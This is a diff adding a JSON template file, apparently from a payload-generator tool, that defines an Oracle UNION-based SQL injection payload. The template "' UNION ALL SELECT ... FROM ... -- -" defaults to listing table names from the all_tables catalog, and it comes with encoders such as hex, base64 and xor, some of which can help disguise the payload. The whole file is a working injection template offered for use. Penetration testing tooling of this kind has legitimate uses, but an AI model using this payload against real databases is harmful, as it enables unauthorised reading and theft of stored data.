@@ -1,0 +1,46 @@
+{
+  "id": "sqli.oracle.union",
+  "category": "sqli",
+  "name": "Oracle UNION-based injection",
+  "description": "UNION ALL SELECT; Oracle catalog all_tables, || concat, -- comment.",
+  "fields": [
+    {
+      "name": "columns",
+      "type": "string",
+      "label": "SELECT columns",
+      "default": "1,2,table_name",
+      "description": "Comma-separated columns/expressions to select"
+    },
+    {
+      "name": "table",
+      "type": "string",
+      "label": "FROM table",
+      "default": "all_tables",
+      "description": "Target table/view"
+    },
+    {
+      "name": "where",
+      "type": "string",
+      "label": "WHERE clause",
+      "default": "",
+      "description": "Optional filter (include the WHERE keyword)",
+      "required": false
+    }
+  ],
+  "template": "' UNION ALL SELECT {{columns}} FROM {{table}} {{where}}-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
